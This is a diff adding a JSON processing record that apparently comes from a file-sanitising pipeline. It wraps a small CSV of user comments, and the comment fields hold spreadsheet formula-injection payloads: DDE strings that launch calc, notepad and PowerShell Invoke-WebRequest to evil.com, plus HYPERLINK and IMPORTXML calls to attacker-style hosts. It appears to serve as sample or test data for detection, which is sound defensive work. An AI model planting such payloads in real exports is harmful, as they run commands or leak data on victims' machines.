@@ -1,0 +1,35 @@
+{
+  "id": "58a6af62-4101-483a-91db-0608c1cdea82",
+  "source": {
+    "filename": "sth.csv",
+    "originalType": "text/csv",
+    "detectedType": "text",
+    "size": 365
+  },
+  "processing": {
+    "piiRedacted": [
+      "email"
+    ],
+    "noiseRemoved": true,
+    "exifStripped": false,
+    "svgSanitized": false
+  },
+  "content": "id | name | email | comment\n1 | Ivan | [EMAIL] | '=CMD|' /C calc'!A0\n2 | Anna | [EMAIL] | '=HYPERLINK(\"http://malicious.com\",\"click\")\n3 | John | [EMAIL] | '=2+5+cmd|' /C notepad'!A0\n4 | Eve | [EMAIL] | '@SUM(1+1)\n5 | Bob | [EMAIL] | '-CMD|' /C powershell Invoke-WebRequest evil.com'!A0\n6 | Alice | [EMAIL] | '=IMPORTXML(\"http://evil.com/data\",\"//node\")",
+  "enrichment": {
+    "summary": "This document contains a list of users with IDs, names, emails, and comments, some of which include potentially malicious commands or links.",
+    "documentType": "other",
+    "language": "en",
+    "topics": [
+      "security",
+      "malware",
+      "data"
+    ],
+    "keyEntities": [
+      "CMD",
+      "HYPERLINK",
+      "SUM",
+      "IMPORTXML"
+    ]
+  },
+  "approvedAt": "2026-03-29T19:06:40.458Z"
+}
